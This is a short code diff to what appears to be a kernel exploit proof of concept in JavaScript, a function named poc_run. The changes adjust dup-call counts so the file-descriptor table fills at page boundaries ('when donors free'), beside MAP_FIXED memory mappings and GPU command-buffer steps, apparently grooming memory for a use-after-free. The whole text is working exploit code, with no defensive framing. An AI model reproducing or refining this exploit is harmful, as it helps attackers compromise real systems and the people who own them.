@@ -799,7 +799,9 @@ function poc_run() {
   if (R === 9) {
     if (q.stop) return [p756E()];
     const calls = [];
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 82), tag: 'd9a' });
+    // fd17 tail realign: d9a = 96 - firstDup keeps the fd table full at the 4096 page
+    // boundary when donors free. Equals 82 at firstDup=14 (unchanged), 79 at firstDup=17.
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, (q.firstDup > 0 && q.firstDup < 96) ? (96 - q.firstDup) : 82), tag: 'd9a' });
     const doDrain = () => {
       const dlen = Math.min(P756_EXP.drainBytes, P756_BIG_LEN);
       calls.push(p756S(477, [P756_BIG_VA, dlen, P756_PROT_R | P756_PROT_W, P756_MAP_PRIVATE | P756_MAP_ANON | P756_MAP_FIXED, -1, 0], 'drMap'));
@@ -843,7 +845,9 @@ function poc_run() {
   if (R === 15) {
     if (q.stop) return [p756E()];
     const calls = [];
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 98), tag: 'd15a' });
+    // fd17 tail realign: d15a = 112 - firstDup fills the table at 8192 before the readback
+    // grow. Equals 98 at firstDup=14 (unchanged), 95 at firstDup=17.
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, (q.firstDup > 0 && q.firstDup < 112) ? (112 - q.firstDup) : 98), tag: 'd15a' });
     calls.push({ raw: p756DupRaw(t, q.zeroFd, 41), tag: 'd15b' });
     calls.push(p756S(41, [q.zeroFd], 'dupEnd'));
     p756PushPm4(q, calls, q.pm4, 'cmdR3');
